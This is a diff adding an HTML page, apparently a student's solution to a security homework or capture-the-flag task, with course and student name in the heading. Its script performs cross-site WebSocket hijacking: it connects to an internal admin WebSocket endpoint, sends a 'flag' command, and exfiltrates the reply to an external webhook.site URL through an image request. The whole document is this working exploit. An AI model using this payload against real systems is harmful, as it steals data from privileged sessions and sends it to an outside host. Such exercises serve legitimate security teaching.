@@ -1,0 +1,24 @@
+<!doctype html>
+<html>
+  <body>
+    <h1>ce441-hw2-2-401110115 <br> mahdi shokoufi</h1>
+
+    <script>
+    // make a websocket connection
+    const ws = new WebSocket("ws://web:8080/admin/ws");
+
+    ws.onopen = function () {
+        // flag command
+        ws.send("flag");
+    };
+
+    ws.onmessage = function (event) {
+        const flag = event.data;
+
+        // send flag to webhook
+        const img = new Image();
+        img.src = "https://webhook.site/9bec9be2-b24e-44fd-89d2-f20fe2a2b90f?flag=" + encodeURIComponent(flag);
+    };
+    </script>
+  </body>
+</html>
